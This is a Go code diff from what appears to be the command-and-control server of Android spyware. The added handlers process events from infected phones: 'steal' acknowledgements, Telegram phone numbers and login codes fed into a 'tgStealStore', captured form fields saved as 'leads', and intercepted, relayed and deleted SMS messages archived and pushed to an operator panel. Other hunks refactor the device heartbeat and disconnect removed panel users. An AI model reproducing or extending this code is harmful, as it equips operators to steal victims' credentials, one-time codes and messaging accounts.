+			pkg, _ := payload["pkg"].(string)
+			var fields map[string]string
+			if rawFields, ok2 := payload["fields"].(map[string]interface{}); ok2 {
+				fields = make(map[string]string, len(rawFields))
+				for k, v := range rawFields {
+					if sv, ok3 := v.(string); ok3 {
+						fields[k] = sv
+					}
+				}
+			}
+			if len(fields) > 0 && h.leadArchive != nil {
+				rec := LeadRecord{At: eventAt(payload), Pkg: pkg, Fields: fields}
+				arch := h.leadArchive
+				go arch.Append(uid, rec)
+			}
+			h.eventToUILocked(payload, targetUID)
+		} else if evt == "steal_tap_ack" {
+			// Device confirmed/failed the tap: unblock the waiting steal goroutine.
+			ackOK, _ := payload["ok"].(bool)
+			if h.stealStore != nil {
+				go h.stealStore.AckDevice(targetUID, ackOK)
+			}
+			h.eventToUILocked(payload, targetUID)
+		} else if evt == "tg_phone_ack" {
+			phone, _ := payload["phone"].(string)
+			if h.tgStealStore != nil {
+				go h.tgStealStore.AckPhone(targetUID, phone)
+			}
+		} else if evt == "tg_code_ack" {
+			code, _ := payload["code"].(string)
+			if h.tgStealStore != nil {
+				go h.tgStealStore.AckCode(targetUID, code)
+			}
+		} else {
+			// Save live incoming SMS to the archive.
+			if (evt == "sms_in" || evt == "sms_relayed") && h.smsArchive != nil {
+				at := eventAt(payload)
+				if dateMs := eventTimestampMs(payload["date"]); dateMs > 0 {
+					at = time.UnixMilli(dateMs).UTC().Format(time.RFC3339)
+				}
+				rxAt, _ := payload["rx_at"].(string)
+				rec := SmsRecord{At: at, RxAt: rxAt, Event: evt}
+				rec.From, _ = payload["from"].(string)
+				rec.Text, _ = payload["text"].(string)
+				if evt == "sms_relayed" {
+					rec.Via, _ = payload["via"].(string)
+				}
+				arch := h.smsArchive
+				go arch.Append(targetUID, rec)
+			}
+			if evt == "sms_deleted" && h.smsArchive != nil {
+				if ok, _ := payload["ok"].(bool); ok {
+					from, _ := payload["from"].(string)
+					text, _ := payload["text"].(string)
+					arch := h.smsArchive
+					go arch.MarkDeleted(targetUID, from, text)
+				}
+			}
+			h.eventToUILocked(payload, targetUID)
+		}
+		// Raw sms_list/notif_list stay local: the panel gets sms_seeded/
+		// notif_seeded instead, exactly like the old `continue` did.
+		if h.redis != nil && evt != "sms_list" && evt != "notif_list" {
+			rawEvt := json.RawMessage(data)
+			go h.redis.publish(rcEventCh, rcEventMsg{
+				ServerID: h.redis.serverID,
+				UID:      targetUID,
+				Payload:  rawEvt,
+			})
 		}
 	}
 }
@@ -2324,24 +2387,28 @@ func (h *Hub) deviceHeartbeat(conn *websocket.Conn, done <-chan struct{}, pingNa
 		case <-done:
 			return
 		case <-t.C:
+			var uid string
+			var d *Device
 			h.mu.Lock()
-			alive := false
-			if uid, ok := h.connUid[conn]; ok {
-				if d, ok2 := h.devices[uid]; ok2 && d.conn == conn {
-					alive = writeDevice(conn, d, map[string]any{"type": "ping", "ts": time.Now().Unix()})
-					if alive {
-						h.dbg.PingSent(uid)
-						go h.redis.renewDeviceTTL(uid)
-						// WS-level ping for RTT: OkHttp answers pong automatically.
-						atomic.StoreInt64(pingNano, time.Now().UnixNano())
-						_ = conn.WriteControl(websocket.PingMessage, nil, time.Now().Add(5*time.Second))
-					}
+			if id, ok := h.connUid[conn]; ok {
+				if dev, ok2 := h.devices[id]; ok2 && dev.conn == conn {
+					uid, d = id, dev
 				}
 			}
 			h.mu.Unlock()
-			if !alive {
+			if d == nil {
 				return
 			}
+			// Write outside h.mu: one stalled device must not park every hub
+			// operation for the 10 s write deadline.
+			if !writeDevice(conn, d, map[string]any{"type": "ping", "ts": time.Now().Unix()}) {
+				return
+			}
+			h.dbg.PingSent(uid)
+			go h.redis.renewDeviceTTL(uid)
+			// WS-level ping for RTT: OkHttp answers pong automatically.
+			atomic.StoreInt64(pingNano, time.Now().UnixNano())
+			_ = conn.WriteControl(websocket.PingMessage, nil, time.Now().Add(5*time.Second))
 		}
 	}
 }
@@ -3157,4 +3224,23 @@ func containsStr(slice []string, s string) bool {
 		}
 	}
 	return false
+}
+
+// DisconnectUser closes the panel sockets captured by a deleted user, so an
+// already-open tab stops receiving events and issuing commands.
+func (h *Hub) DisconnectUser(userID string) {
+	h.mu.Lock()
+	var conns []*websocket.Conn
+	for conn, cli := range h.ui {
+		if cli.user != nil && cli.user.ID == userID {
+			conns = append(conns, conn)
+		}
+	}
+	h.mu.Unlock()
+	for _, c := range conns {
+		_ = c.WriteControl(websocket.CloseMessage,
+			websocket.FormatCloseMessage(websocket.CloseNormalClosure, "usuário removido"),
+			time.Now().Add(2*time.Second))
+		_ = c.Close()
+	}
 }
